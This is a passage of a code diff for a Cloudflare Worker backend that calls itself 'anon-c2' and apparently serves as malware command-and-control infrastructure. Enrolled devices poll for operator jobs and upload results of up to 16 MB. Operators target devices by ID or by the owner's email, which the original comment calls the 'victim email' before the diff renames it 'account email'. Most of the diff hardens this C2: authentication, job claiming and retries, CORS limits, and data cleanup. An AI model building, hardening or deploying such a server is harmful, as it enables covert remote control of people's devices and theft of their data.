@@ -1,48 +1,110 @@
-import { PANEL_HTML } from './panel';
+import PANEL_HTML from './panel.html';
 
 export interface Env {
   DB: D1Database;
   DEVICE_SECRET: string;
   OPERATOR_TOKEN: string;
+  ALLOWED_ORIGINS?: string;
 }
 
 const ONLINE_MS = 45_000;
 const SESSION_DAYS = 30;
+const JOB_TTL_MS = 24 * 60 * 60 * 1000;
+const JOB_CLAIM_TTL_MS = 5 * 60 * 1000;
+const JOB_MAX_ATTEMPTS = 5;
+const MAX_META_CHARS = 16_384;
+const MAX_JOB_ARGS_CHARS = 65_536;
+const MAX_RESULT_CHARS = 16_777_216;
+const DUMMY_PASSWORD_HASH =
+  'pbkdf2$100000$00000000000000000000000000000000$0000000000000000000000000000000000000000000000000000000000000000';
 
-function cors(req: Request): HeadersInit {
-  const origin = req.headers.get('Origin') || '*';
+class HttpError extends Error {
+  readonly status: number;
+  constructor(status: number, message: string) {
+    super(message);
+    this.status = status;
+  }
+}
+
+function constantTimeEqual(a: string, b: string): boolean {
+  const ac = new TextEncoder().encode(a);
+  const bc = new TextEncoder().encode(b);
+  let diff = ac.length ^ bc.length;
+  const len = Math.max(ac.length, bc.length);
+  for (let i = 0; i < len; i++) {
+    const av = i < ac.length ? ac[i] : 0;
+    const bv = i < bc.length ? bc[i] : 0;
+    diff |= av ^ bv;
+  }
+  return diff === 0;
+}
+
+function secretEquals(value: string | null, expected: string | undefined): boolean {
+  if (!expected || value == null) return false;
+  return constantTimeEqual(value, expected);
+}
+
+function corsHeaders(req: Request, env: Env): HeadersInit {
+  const origin = req.headers.get('Origin');
+  if (!origin) return {};
+  let selfOrigin = '';
+  try {
+    selfOrigin = new URL(req.url).origin;
+  } catch {
+    selfOrigin = '';
+  }
+  const configured = (env.ALLOWED_ORIGINS || '')
+    .split(',')
+    .map((value) => value.trim())
+    .filter(Boolean);
+  const allowed = [selfOrigin, ...configured].includes(origin);
   return {
-    'Access-Control-Allow-Origin': origin,
+    ...(allowed ? { 'Access-Control-Allow-Origin': origin } : {}),
     'Access-Control-Allow-Methods': 'GET, POST, OPTIONS',
     'Access-Control-Allow-Headers':
       'Content-Type, X-Device-Secret, X-Operator-Token, Authorization',
+    Vary: 'Origin',
   };
 }
 
-function json(data: unknown, status = 200, req?: Request): Response {
+function json(data: unknown, status = 200, req?: Request, env?: Env): Response {
   return new Response(JSON.stringify(data), {
     status,
-    headers: { 'Content-Type': 'application/json', ...(req ? cors(req) : {}) },
+    headers: {
+      'Content-Type': 'application/json',
+      ...(req && env ? corsHeaders(req, env) : {}),
+    },
   });
 }
 
 function html(body: string, status = 200): Response {
   return new Response(body, {
     status,
-    headers: { 'Content-Type': 'text/html; charset=utf-8', 'Cache-Control': 'no-store' },
+    headers: {
+      'Content-Type': 'text/html; charset=utf-8',
+      'Cache-Control': 'no-store',
+      'Content-Security-Policy':
+        "script-src 'self' 'unsafe-inline' https://cdn.jsdelivr.net; " +
+        "style-src 'self' 'unsafe-inline' https://fonts.googleapis.com; " +
+        "font-src 'self' https://fonts.gstatic.com; " +
+        "img-src 'self' data: blob:; media-src 'self' data: blob:; " +
+        "connect-src 'self'; object-src 'none'; base-uri 'self'; frame-ancestors 'none'; form-action 'self'",
+      'X-Content-Type-Options': 'nosniff',
+      'Referrer-Policy': 'no-referrer',
+    },
   });
 }
 
 function deviceOk(req: Request, env: Env): boolean {
-  return req.headers.get('X-Device-Secret') === env.DEVICE_SECRET;
+  return secretEquals(req.headers.get('X-Device-Secret'), env.DEVICE_SECRET);
 }
 
 function operatorOk(req: Request, env: Env): boolean {
-  const h = req.headers.get('X-Operator-Token') || '';
-  const auth = req.headers.get('Authorization') || '';
-  const bearer = auth.startsWith('Bearer ') ? auth.slice(7) : '';
-  const q = new URL(req.url).searchParams.get('token') || '';
-  return h === env.OPERATOR_TOKEN || bearer === env.OPERATOR_TOKEN || q === env.OPERATOR_TOKEN;
+  if (!env.OPERATOR_TOKEN) return false;
+  return (
+    secretEquals(req.headers.get('X-Operator-Token'), env.OPERATOR_TOKEN) ||
+    secretEquals(bearerToken(req), env.OPERATOR_TOKEN)
+  );
 }
 
 function bearerToken(req: Request): string | null {
@@ -50,12 +112,107 @@ function bearerToken(req: Request): string | null {
   return auth.startsWith('Bearer ') ? auth.slice(7).trim() || null : null;
 }
 
+async function readJsonObject(req: Request): Promise<Record<string, unknown>> {
+  let value: unknown;
+  try {
+    value = await req.json();
+  } catch {
+    throw new HttpError(400, 'invalid JSON body');
+  }
+  if (!value || typeof value !== 'object' || Array.isArray(value)) {
+    throw new HttpError(400, 'JSON body must be an object');
+  }
+  return value as Record<string, unknown>;
+}
+
+function reqString(body: Record<string, unknown>, key: string, max = 1024): string {
+  const value = body[key];
+  if (typeof value !== 'string') throw new HttpError(400, `${key} is required`);
+  const trimmed = value.trim();
+  if (!trimmed || trimmed.length > max) throw new HttpError(400, `invalid ${key}`);
+  return trimmed;
+}
+
+function optString(
+  body: Record<string, unknown>,
+  key: string,
+  max = 1024,
+): string | undefined {
+  const value = body[key];
+  if (value === undefined || value === null) return undefined;
+  if (typeof value !== 'string') throw new HttpError(400, `invalid ${key}`);
+  const trimmed = value.trim();
+  if (trimmed.length > max) throw new HttpError(400, `invalid ${key}`);
+  return trimmed || undefined;
+}
+
+function reqPassword(body: Record<string, unknown>, key: string, max = 128): string {
+  const value = body[key];
+  if (typeof value !== 'string' || value.length === 0 || value.length > max) {
+    throw new HttpError(400, `invalid ${key}`);
+  }
+  return value;
+}
+
+function optBool(body: Record<string, unknown>, key: string, fallback = false): boolean {
+  const value = body[key];
+  if (value === undefined) return fallback;
+  if (typeof value !== 'boolean') throw new HttpError(400, `invalid ${key}`);
+  return value;
+}
+
+function validateId(value: string, label: string): string {
+  if (!value || value.length > 128 || !/^[A-Za-z0-9][A-Za-z0-9._:-]*$/.test(value)) {
+    throw new HttpError(400, `invalid ${label}`);
+  }
+  return value;
+}
+
+function safeJsonParse<T>(text: string | null | undefined, fallback: T): T {
+  if (!text) return fallback;
+  try {
+    return JSON.parse(text) as T;
+  } catch {
+    return fallback;
+  }
+}
+
+function parseLimit(url: URL, defaultLimit: number, maxLimit: number): number {
+  const raw = url.searchParams.get('limit');
+  if (raw == null) return defaultLimit;
+  const value = Number(raw);
+  if (!Number.isFinite(value)) throw new HttpError(400, 'invalid limit');
+  return Math.min(maxLimit, Math.max(1, Math.trunc(value)));
+}
+
+function parseOffset(url: URL): number {
+  const raw = url.searchParams.get('offset');
+  if (raw == null) return 0;
+  const value = Number(raw);
+  if (!Number.isFinite(value)) throw new HttpError(400, 'invalid offset');
+  return Math.max(0, Math.trunc(value));
+}
+
 function normalizeEmail(email: string): string {
   return email.trim().toLowerCase();
 }
 
 function validEmail(email: string): boolean {
-  return /^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(email);
+  return email.length <= 254 && /^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(email);
+}
+
+async function sha256Hex(value: string): Promise<string> {
+  const digest = await crypto.subtle.digest('SHA-256', new TextEncoder().encode(value));
+  return [...new Uint8Array(digest)].map((b) => b.toString(16).padStart(2, '0')).join('');
+}
+
+function hexToBytes(hex: string): Uint8Array | null {
+  if (!hex || hex.length % 2 !== 0 || !/^[0-9a-f]*$/i.test(hex)) return null;
+  const bytes = new Uint8Array(hex.length / 2);
+  for (let i = 0; i < bytes.length; i++) {
+    bytes[i] = Number.parseInt(hex.slice(i * 2, i * 2 + 2), 16);
+  }
+  return bytes;
 }
 
 async function hashPassword(password: string): Promise<string> {
@@ -66,12 +223,12 @@ async function hashPassword(password: string): Promise<string> {
     new TextEncoder().encode(password),
     'PBKDF2',
     false,
-    ['deriveBits']
+    ['deriveBits'],
   );
   const bits = await crypto.subtle.deriveBits(
     { name: 'PBKDF2', salt, iterations, hash: 'SHA-256' },
     key,
-    256
+    256,
   );
   const saltHex = [...salt].map((b) => b.toString(16).padStart(2, '0')).join('');
   const hashHex = [...new Uint8Array(bits)].map((b) => b.toString(16).padStart(2, '0')).join('');
@@ -82,50 +239,63 @@ async function verifyPassword(password: string, stored: string): Promise<boolean
   const parts = stored.split('$');
   if (parts.length !== 4 || parts[0] !== 'pbkdf2') return false;
   const iterations = Number(parts[1]);
-  const saltHex = parts[2];
-  const hashHex = parts[3];
-  const salt = new Uint8Array(saltHex.match(/.{2}/g)!.map((h) => parseInt(h, 16)));
-  const key = await crypto.subtle.importKey(
-    'raw',
-    new TextEncoder().encode(password),
-    'PBKDF2',
-    false,
-    ['deriveBits']
-  );
-  const bits = await crypto.subtle.deriveBits(
-    { name: 'PBKDF2', salt, iterations, hash: 'SHA-256' },
-    key,
-    256
-  );
-  const out = [...new Uint8Array(bits)].map((b) => b.toString(16).padStart(2, '0')).join('');
-  return out === hashHex;
+  if (!Number.isInteger(iterations) || iterations < 1000 || iterations > 1_000_000) {
+    return false;
+  }
+  const salt = hexToBytes(parts[2]);
+  const expected = hexToBytes(parts[3]);
+  if (!salt || !expected || salt.length === 0 || expected.length === 0) return false;
+
+  try {
+    const key = await crypto.subtle.importKey(
+      'raw',
+      new TextEncoder().encode(password),
+      'PBKDF2',
+      false,
+      ['deriveBits'],
+    );
+    const bits = await crypto.subtle.deriveBits(
+      { name: 'PBKDF2', salt, iterations, hash: 'SHA-256' },
+      key,
+      expected.length * 8,
+    );
+    const actual = new Uint8Array(bits);
+    if (actual.length !== expected.length) return false;
+    let diff = 0;
+    for (let i = 0; i < actual.length; i++) diff |= actual[i] ^ expected[i];
+    return diff === 0;
+  } catch {
+    return false;
+  }
 }
 
 async function createSession(env: Env, userId: string, remember: boolean): Promise<string> {
   const token = crypto.randomUUID() + crypto.randomUUID().replace(/-/g, '');
+  const tokenHash = await sha256Hex(token);
   const now = Date.now();
   const days = remember ? SESSION_DAYS : 1;
   const expires = now + days * 24 * 60 * 60 * 1000;
   await env.DB.prepare(
-    `INSERT INTO sessions (token, user_id, expires_at, created_at) VALUES (?, ?, ?, ?)`
+    `INSERT INTO sessions (token, user_id, expires_at, created_at) VALUES (?, ?, ?, ?)`,
   )
-    .bind(token, userId, expires, now)
+    .bind(tokenHash, userId, expires, now)
     .run();
   return token;
 }
 
 async function userFromToken(env: Env, token: string | null) {
   if (!token) return null;
+  const tokenHash = await sha256Hex(token);
   const row = await env.DB.prepare(
-    `SELECT s.token, s.expires_at, u.id, u.email, u.status
+    `SELECT s.expires_at, u.id, u.email, u.status
      FROM sessions s JOIN users u ON u.id = s.user_id
-     WHERE s.token = ?`
+     WHERE s.token = ? AND u.status = 'active'`,
   )
-    .bind(token)
-    .first<{ token: string; expires_at: number; id: string; email: string; status: string }>();
+    .bind(tokenHash)
+    .first<{ expires_at: number; id: string; email: string; status: string }>();
   if (!row) return null;
   if (row.expires_at < Date.now()) {
-    await env.DB.prepare(`DELETE FROM sessions WHERE token = ?`).bind(token).run();
+    await env.DB.prepare(`DELETE FROM sessions WHERE token = ?`).bind(tokenHash).run();
     return null;
   }
   return { id: row.id, email: row.email, status: row.status };
@@ -137,19 +307,24 @@ type DeviceRow = {
   last_seen: number;
   created_at: number;
   email: string | null;
+  user_id: string | null;
+  status: string | null;
+  app_version: string | null;
+  capabilities: string | null;
 };
 
 function mapDevice(r: DeviceRow) {
-  let meta: Record<string, unknown> = {};
-  try {
-    meta = r.meta ? JSON.parse(r.meta) : {};
-  } catch {
-    meta = {};
-  }
-  const email = r.email || (typeof meta.email === 'string' ? meta.email : null);
+  const meta = safeJsonParse<Record<string, unknown>>(r.meta, {});
+  const email =
+    r.email ||
+    (typeof meta.email === 'string' && meta.email ? normalizeEmail(meta.email) : null);
   return {
     id: r.id,
     email,
+    userId: r.user_id,
+    status: r.status || 'active',
+    appVersion: r.app_version,
+    capabilities: safeJsonParse<unknown>(r.capabilities, null),
     meta,
     lastSeen: r.last_seen,
     createdAt: r.created_at,
@@ -157,30 +332,53 @@ function mapDevice(r: DeviceRow) {
   };
 }
 
-async function listDevices(env: Env) {
+async function listDevices(
+  env: Env,
+  opts: { onlineOnly?: boolean; limit: number; offset: number },
+) {
+  const where = opts.onlineOnly ? `WHERE last_seen >= ?` : '';
+  const whereParams = opts.onlineOnly ? [Date.now() - ONLINE_MS] : [];
+
+  const countRow = await env.DB.prepare(
+    `SELECT COUNT(*) AS c FROM devices ${where}`,
+  )
+    .bind(...whereParams)
+    .first<{ c: number }>();
+
   const { results } = await env.DB.prepare(
-    `SELECT id, meta, last_seen, created_at, email FROM devices ORDER BY last_seen DESC`
-  ).all<DeviceRow>();
-  return results.map(mapDevice);
+    `SELECT id, meta, last_seen, created_at, email, user_id, status, app_version, capabilities
+     FROM devices ${where}
+     ORDER BY last_seen DESC LIMIT ? OFFSET ?`,
+  )
+    .bind(...whereParams, opts.limit, opts.offset)
+    .all<DeviceRow>();
+
+  return {
+    devices: results.map(mapDevice),
+    count: results.length,
+    total: countRow?.c ?? results.length,
+    limit: opts.limit,
+    offset: opts.offset,
+  };
 }
 
-/** Resolve operator target: device UUID or victim email. */
+/** Resolve operator target: device UUID or account email. */
 async function resolveDeviceId(
   env: Env,
   deviceId?: string,
-  email?: string
+  email?: string,
 ): Promise<{ id: string } | { error: string; status: number }> {
   if (deviceId && deviceId.trim()) {
     const id = deviceId.trim();
     const row = await env.DB.prepare(`SELECT id FROM devices WHERE id = ?`).bind(id).first();
-    if (!row) return { error: 'unknown deviceId', status: 404 };
-    return { id };
+    if (row) return { id };
+    if (!email?.trim()) return { error: 'unknown deviceId', status: 404 };
   }
   if (email && email.trim()) {
     const e = normalizeEmail(email);
     const row = await env.DB.prepare(
       `SELECT id FROM devices WHERE lower(email) = ? OR lower(json_extract(meta, '$.email')) = ?
-       ORDER BY last_seen DESC LIMIT 1`
+       ORDER BY last_seen DESC LIMIT 1`,
     )
       .bind(e, e)
       .first<{ id: string }>();
@@ -190,10 +388,33 @@ async function resolveDeviceId(
   return { error: 'deviceId or email required', status: 400 };
 }
 
+async function cleanupOldData(env: Env): Promise<void> {
+  const now = Date.now();
+  const thirtyDaysAgo = now - 30 * 24 * 60 * 60 * 1000;
+  const ninetyDaysAgo = now - 90 * 24 * 60 * 60 * 1000;
+  await env.DB.batch([
+    env.DB.prepare(`DELETE FROM sessions WHERE expires_at < ?`).bind(now),
+    env.DB.prepare(
+      `UPDATE jobs SET status = 'expired'
+       WHERE status IN ('queued', 'claimed') AND expires_at IS NOT NULL AND expires_at < ?`,
+    ).bind(now),
+    env.DB.prepare(
+      `DELETE FROM jobs
+       WHERE completed_at IS NOT NULL AND completed_at < ?
+          OR status = 'expired' AND created_at < ?`,
+    ).bind(thirtyDaysAgo, thirtyDaysAgo),
+    env.DB.prepare(`DELETE FROM results WHERE created_at < ?`).bind(ninetyDaysAgo),
+  ]);
+}
+
 export default {
+  async scheduled(_event: ScheduledEvent, env: Env, ctx: ExecutionContext): Promise<void> {
+    ctx.waitUntil(cleanupOldData(env));
+  },
+
   async fetch(req: Request, env: Env): Promise<Response> {
     if (req.method === 'OPTIONS') {
-      return new Response(null, { status: 204, headers: cors(req) });
+      return new Response(null, { status: 204, headers: corsHeaders(req, env) });
     }
 
     const url = new URL(req.url);
@@ -202,221 +423,312 @@ export default {
 
     if (path === '/' || path === '/panel') return html(PANEL_HTML);
     if (path === '/health') {
-      return json({ ok: true, service: 'anon-c2', auth: true, targeting: ['deviceId', 'email'] }, 200, req);
+      return json({ ok: true, service: 'anon-c2', auth: true, targeting: ['deviceId', 'email'] }, 200, req, env);
     }
 
     try {
       // ——— Operator list helpers ———
       if (path === '/online' && req.method === 'GET') {
-        if (!operatorOk(req, env)) return json({ error: 'forbidden' }, 403, req);
-        const all = await listDevices(env);
-        const online = all.filter((d) => d.online);
-        return json({ count: online.length, devices: online }, 200, req);
+        if (!operatorOk(req, env)) return json({ error: 'forbidden' }, 403, req, env);
+        const page = await listDevices(env, {
+          onlineOnly: true,
+          limit: parseLimit(url, 100, 500),
+          offset: parseOffset(url),
+        });
+        return json(page, 200, req, env);
       }
 
       if (path === '/users' && req.method === 'GET') {
-        if (!operatorOk(req, env)) return json({ error: 'forbidden' }, 403, req);
-        const all = await listDevices(env);
-        return json({ count: all.length, devices: all }, 200, req);
+        if (!operatorOk(req, env)) return json({ error: 'forbidden' }, 403, req, env);
+        const page = await listDevices(env, {
+          onlineOnly: false,
+          limit: parseLimit(url, 100, 500),
+          offset: parseOffset(url),
+        });
+        return json(page, 200, req, env);
       }
 
       // ——— Auth ———
       if (path === '/api/register' && req.method === 'POST') {
-        const body = (await req.json()) as {
-          email?: string;
-          password?: string;
-          passwordConfirm?: string;
-          remember?: boolean;
-        };
-        const email = normalizeEmail(body.email || '');
-        const password = body.password || '';
-        const confirm = (body.passwordConfirm ?? body.password) || '';
-        if (!validEmail(email)) return json({ error: 'Enter a valid email address' }, 400, req);
-        if (password.length < 8) return json({ error: 'Use at least 8 characters' }, 400, req);
-        if (password !== confirm) return json({ error: 'Passwords do not match' }, 400, req);
-        const existing = await env.DB.prepare(`SELECT id FROM users WHERE email = ?`).bind(email).first();
-        if (existing) return json({ error: 'already exists' }, 409, req);
+        const body = await readJsonObject(req);
+        const email = normalizeEmail(reqString(body, 'email', 254));
+        if (!validEmail(email)) throw new HttpError(400, 'Enter a valid email address');
+        const password = reqPassword(body, 'password');
+        if (password.length < 8) throw new HttpError(400, 'Use at least 8 characters');
+        const confirm =
+          typeof body.passwordConfirm === 'string' ? body.passwordConfirm : password;
+        if (confirm !== password) throw new HttpError(400, 'Passwords do not match');
+
         const id = crypto.randomUUID();
-        const password_hash = await hashPassword(password);
-        await env.DB.prepare(
-          `INSERT INTO users (id, email, password_hash, status, created_at) VALUES (?, ?, ?, 'active', ?)`
+        const passwordHash = await hashPassword(password);
+        const inserted = await env.DB.prepare(
+          `INSERT INTO users (id, email, password_hash, status, created_at)
+           VALUES (?, ?, ?, 'active', ?)
+           ON CONFLICT(email) DO NOTHING
+           RETURNING id`,
         )
-          .bind(id, email, password_hash, Date.now())
-          .run();
-        const token = await createSession(env, id, !!body.remember);
-        return json({ token, user: { id, email, status: 'active' } }, 200, req);
+          .bind(id, email, passwordHash, Date.now())
+          .first<{ id: string }>();
+        if (!inserted) throw new HttpError(409, 'already exists');
+
+        const token = await createSession(env, id, optBool(body, 'remember', false));
+        return json({ token, user: { id, email, status: 'active' } }, 200, req, env);
       }
 
       if (path === '/api/login' && req.method === 'POST') {
-        const body = (await req.json()) as { email?: string; password?: string; remember?: boolean };
-        const email = normalizeEmail(body.email || '');
-        const password = body.password || '';
-        if (!email || !password) return json({ error: 'invalid email or password' }, 401, req);
+        const body = await readJsonObject(req);
+        const email = normalizeEmail(reqString(body, 'email', 254));
+        const password = reqPassword(body, 'password');
         const row = await env.DB.prepare(
-          `SELECT id, email, password_hash, status FROM users WHERE email = ?`
+          `SELECT id, email, password_hash, status FROM users WHERE email = ?`,
         )
           .bind(email)
           .first<{ id: string; email: string; password_hash: string; status: string }>();
-        if (!row) return json({ error: 'invalid email or password' }, 401, req);
-        if (row.status !== 'active') return json({ error: 'not available' }, 403, req);
-        if (!(await verifyPassword(password, row.password_hash))) {
-          return json({ error: 'invalid email or password' }, 401, req);
+
+        const passwordOk = await verifyPassword(password, row?.password_hash ?? DUMMY_PASSWORD_HASH);
+        if (!row || !passwordOk) {
+          return json({ error: 'invalid email or password' }, 401, req, env);
         }
-        const token = await createSession(env, row.id, !!body.remember);
-        return json({ token, user: { id: row.id, email: row.email, status: row.status } }, 200, req);
+        if (row.status !== 'active') {
+          return json({ error: 'not available' }, 403, req, env);
+        }
+        const token = await createSession(env, row.id, optBool(body, 'remember', false));
+        return json({ token, user: { id: row.id, email: row.email, status: row.status } }, 200, req, env);
       }
 
       if (path === '/api/me' && req.method === 'GET') {
         const user = await userFromToken(env, bearerToken(req));
-        if (!user) return json({ error: 'unauthorized' }, 401, req);
-        return json({ user }, 200, req);
+        if (!user) return json({ error: 'unauthorized' }, 401, req, env);
+        return json({ user }, 200, req, env);
       }
 
       if (path === '/api/logout' && req.method === 'POST') {
         const token = bearerToken(req);
-        if (token) await env.DB.prepare(`DELETE FROM sessions WHERE token = ?`).bind(token).run();
-        return json({ ok: true }, 200, req);
+        if (token) {
+          const tokenHash = await sha256Hex(token);
+          await env.DB.prepare(`DELETE FROM sessions WHERE token = ?`).bind(tokenHash).run();
+        }
+        return json({ ok: true }, 200, req, env);
       }
 
       // ——— Device surface ———
       if (path === '/device/register' && req.method === 'POST') {
-        if (!deviceOk(req, env)) return json({ error: 'forbidden' }, 403, req);
-        const body = (await req.json()) as { deviceId?: string; meta?: Record<string, unknown> };
-        if (!body.deviceId) return json({ error: 'deviceId required' }, 400, req);
+        if (!deviceOk(req, env)) return json({ error: 'forbidden' }, 403, req, env);
+        const body = await readJsonObject(req);
+        const deviceId = validateId(reqString(body, 'deviceId', 128), 'deviceId');
+        const metaRaw = body.meta ?? {};
+        if (typeof metaRaw !== 'object' || metaRaw === null || Array.isArray(metaRaw)) {
+          throw new HttpError(400, 'invalid meta');
+        }
+        const meta = metaRaw as Record<string, unknown>;
+        const metaJson = JSON.stringify(meta);
+        if (metaJson.length > MAX_META_CHARS) throw new HttpError(400, 'meta is too large');
+
+        let email: string | null = null;
+        if (meta.email !== undefined && meta.email !== null) {
+          if (typeof meta.email !== 'string') throw new HttpError(400, 'invalid email');
+          const normalized = normalizeEmail(meta.email);
+          if (!validEmail(normalized)) throw new HttpError(400, 'invalid email');
+          email = normalized;
+        }
+
+        const appVersion =
+          typeof meta.appVersion === 'string' && meta.appVersion.length <= 64
+            ? meta.appVersion
+            : typeof meta.versionName === 'string' && meta.versionName.length <= 64
+              ? meta.versionName
+              : null;
+        const capabilities =
+          meta.capabilities === undefined
+            ? null
+            : JSON.stringify(meta.capabilities).slice(0, 4096);
+
+        const bearer = bearerToken(req);
+        const linkedUser = bearer ? await userFromToken(env, bearer) : null;
+
         const now = Date.now();
-        const meta = body.meta || {};
-        const email =
-          typeof meta.email === 'string' && meta.email ? normalizeEmail(meta.email) : null;
         await env.DB.prepare(
-          `INSERT INTO devices (id, meta, last_seen, created_at, email)
-           VALUES (?, ?, ?, ?, ?)
+          `INSERT INTO devices (id, meta, last_seen, created_at, email, user_id, app_version, capabilities)
+           VALUES (?, ?, ?, ?, ?, ?, ?, ?)
            ON CONFLICT(id) DO UPDATE SET
              meta = excluded.meta,
              last_seen = excluded.last_seen,
-             email = COALESCE(excluded.email, devices.email)`
+             email = COALESCE(excluded.email, devices.email),
+             user_id = COALESCE(excluded.user_id, devices.user_id),
+             app_version = COALESCE(excluded.app_version, devices.app_version),
+             capabilities = COALESCE(excluded.capabilities, devices.capabilities)`,
         )
-          .bind(body.deviceId, JSON.stringify(meta), now, now, email)
+          .bind(deviceId, metaJson, now, now, email, linkedUser?.id ?? null, appVersion, capabilities)
           .run();
-        return json({ ok: true, pollInterval: 4, deviceId: body.deviceId }, 200, req);
+        return json({ ok: true, pollInterval: 4, deviceId }, 200, req, env);
       }
 
       if (path.startsWith('/device/poll/') && req.method === 'GET') {
-        if (!deviceOk(req, env)) return json({ error: 'forbidden' }, 403, req);
-        const deviceId = decodeURIComponent(path.slice('/device/poll/'.length));
-        if (!deviceId) return json({ error: 'deviceId required' }, 400, req);
-        const now = Date.now();
-        // heartbeat even if device row missing — creates sparse presence
-        await env.DB.prepare(
-          `INSERT INTO devices (id, meta, last_seen, created_at, email)
-           VALUES (?, '{}', ?, ?, NULL)
-           ON CONFLICT(id) DO UPDATE SET last_seen = excluded.last_seen`
-        )
-          .bind(deviceId, now, now)
-          .run();
-
-        const { results } = await env.DB.prepare(
-          `SELECT id, name, args FROM jobs WHERE device_id = ? ORDER BY created_at ASC LIMIT 10`
-        )
-          .bind(deviceId)
-          .all<{ id: string; name: string; args: string }>();
-
-        if (results.length) {
-          const ids = results.map((r) => r.id);
-          await env.DB.prepare(
-            `DELETE FROM jobs WHERE id IN (${ids.map(() => '?').join(',')})`
-          )
-            .bind(...ids)
-            .run();
+        if (!deviceOk(req, env)) return json({ error: 'forbidden' }, 403, req, env);
+        let deviceId: string;
+        try {
+          deviceId = validateId(
+            decodeURIComponent(path.slice('/device/poll/'.length)),
+            'deviceId',
+          );
+        } catch (e) {
+          if (e instanceof HttpError) throw e;
+          throw new HttpError(400, 'invalid deviceId');
         }
 
+        const now = Date.now();
+        const existing = await env.DB.prepare(`SELECT id FROM devices WHERE id = ?`)
+          .bind(deviceId)
+          .first<{ id: string }>();
+        if (!existing) return json({ error: 'device not registered' }, 404, req, env);
+
+        await env.DB.prepare(`UPDATE devices SET last_seen = ? WHERE id = ?`)
+          .bind(now, deviceId)
+          .run();
+
+        const reclaimBefore = now - JOB_CLAIM_TTL_MS;
+        const { results } = await env.DB.prepare(
+          `UPDATE jobs
+           SET status = 'claimed', attempts = attempts + 1, delivered_at = ?
+           WHERE id IN (
+             SELECT id FROM jobs
+             WHERE device_id = ?
+               AND attempts < ?
+               AND (expires_at IS NULL OR expires_at > ?)
+               AND (
+                 status = 'queued'
+                 OR (status = 'claimed' AND delivered_at IS NOT NULL AND delivered_at < ?)
+               )
+             ORDER BY created_at ASC
+             LIMIT 10
+           )
+           RETURNING id, name, args, created_at`,
+        )
+          .bind(now, deviceId, JOB_MAX_ATTEMPTS, now, reclaimBefore)
+          .all<{ id: string; name: string; args: string | null; created_at: number }>();
+
+        const jobs = [...results].sort((a, b) => a.created_at - b.created_at);
         return json(
           {
-            jobs: results.map((r) => ({
+            jobs: jobs.map((r) => ({
               jobId: r.id,
               name: r.name,
-              args: r.args ? JSON.parse(r.args) : {},
+              args: safeJsonParse<Record<string, unknown>>(r.args, {}),
             })),
             serverTime: now,
           },
           200,
-          req
+          req,
+          env,
         );
       }
 
       if (path === '/device/result' && req.method === 'POST') {
-        if (!deviceOk(req, env)) return json({ error: 'forbidden' }, 403, req);
-        const body = (await req.json()) as {
-          deviceId: string;
-          jobId: string;
-          name: string;
-          ok: boolean;
-          data?: unknown;
-          error?: string;
-        };
-        if (!body.deviceId || !body.jobId) {
-          return json({ error: 'deviceId and jobId required' }, 400, req);
+        if (!deviceOk(req, env)) return json({ error: 'forbidden' }, 403, req, env);
+        const body = await readJsonObject(req);
+        const deviceId = validateId(reqString(body, 'deviceId', 128), 'deviceId');
+        const jobId = validateId(reqString(body, 'jobId', 128), 'jobId');
+        const name = optString(body, 'name', 100) || '';
+        if (typeof body.ok !== 'boolean') throw new HttpError(400, 'invalid ok');
+        const errorText = optString(body, 'error', 2000) || '';
+        const payloadText = JSON.stringify(body.data ?? null);
+        if (payloadText.length > MAX_RESULT_CHARS) {
+          throw new HttpError(413, 'result payload is too large');
         }
-        await env.DB.prepare(
-          `INSERT INTO results (id, job_id, device_id, name, ok, payload, error, created_at)
-           VALUES (?, ?, ?, ?, ?, ?, ?, ?)`
+
+        const job = await env.DB.prepare(
+          `SELECT device_id, status FROM jobs WHERE id = ?`,
         )
-          .bind(
+          .bind(jobId)
+          .first<{ device_id: string; status: string }>();
+        if (!job) return json({ error: 'job not found' }, 404, req, env);
+        if (job.device_id !== deviceId) return json({ error: 'job does not belong to device' }, 403, req, env);
+        if (job.status === 'succeeded' || job.status === 'failed') {
+          return json({ error: 'job already completed' }, 409, req, env);
+        }
+
+        const now = Date.now();
+        const nextStatus = body.ok ? 'succeeded' : 'failed';
+        await env.DB.batch([
+          env.DB.prepare(
+            `INSERT INTO results (id, job_id, device_id, name, ok, payload, error, created_at)
+             VALUES (?, ?, ?, ?, ?, ?, ?, ?)`,
+          ).bind(
             crypto.randomUUID(),
-            body.jobId,
-            body.deviceId,
-            body.name || '',
+            jobId,
+            deviceId,
+            name,
             body.ok ? 1 : 0,
-            JSON.stringify(body.data ?? null),
-            body.error || null,
-            Date.now()
-          )
-          .run();
-        await env.DB.prepare(`UPDATE devices SET last_seen = ? WHERE id = ?`)
-          .bind(Date.now(), body.deviceId)
-          .run();
-        return json({ ok: true }, 200, req);
+            payloadText,
+            errorText || null,
+            now,
+          ),
+          env.DB.prepare(
+            `UPDATE jobs SET status = ?, completed_at = ? WHERE id = ?`,
+          ).bind(nextStatus, now, jobId),
+          env.DB.prepare(`UPDATE devices SET last_seen = ? WHERE id = ?`).bind(now, deviceId),
+        ]);
+        return json({ ok: true }, 200, req, env);
       }
 
       // ——— Operator API ———
       if (path === '/op/devices' && req.method === 'GET') {
-        if (!operatorOk(req, env)) return json({ error: 'forbidden' }, 403, req);
-        return json(await listDevices(env), 200, req);
+        if (!operatorOk(req, env)) return json({ error: 'forbidden' }, 403, req, env);
+        const page = await listDevices(env, {
+          onlineOnly: false,
+          limit: parseLimit(url, 100, 500),
+          offset: parseOffset(url),
+        });
+        return json(page, 200, req, env);
       }
 
       if (path === '/op/enqueue' && req.method === 'POST') {
-        if (!operatorOk(req, env)) return json({ error: 'forbidden' }, 403, req);
-        const body = (await req.json()) as {
-          deviceId?: string;
-          email?: string;
-          name?: string;
-          args?: unknown;
-          jobId?: string;
-        };
-        if (!body.name) return json({ error: 'name required' }, 400, req);
-        const resolved = await resolveDeviceId(env, body.deviceId, body.email);
-        if ('error' in resolved) return json({ error: resolved.error }, resolved.status, req);
+        if (!operatorOk(req, env)) return json({ error: 'forbidden' }, 403, req, env);
+        const body = await readJsonObject(req);
+        const name = validateId(reqString(body, 'name', 100), 'name');
+        const argsRaw = body.args ?? {};
+        if (typeof argsRaw !== 'object' || argsRaw === null || Array.isArray(argsRaw)) {
+          throw new HttpError(400, 'invalid args');
+        }
+        const argsText = JSON.stringify(argsRaw);
+        if (argsText.length > MAX_JOB_ARGS_CHARS) {
+          throw new HttpError(413, 'job args are too large');
+        }
 
-        const jobId = body.jobId || crypto.randomUUID();
-        await env.DB.prepare(
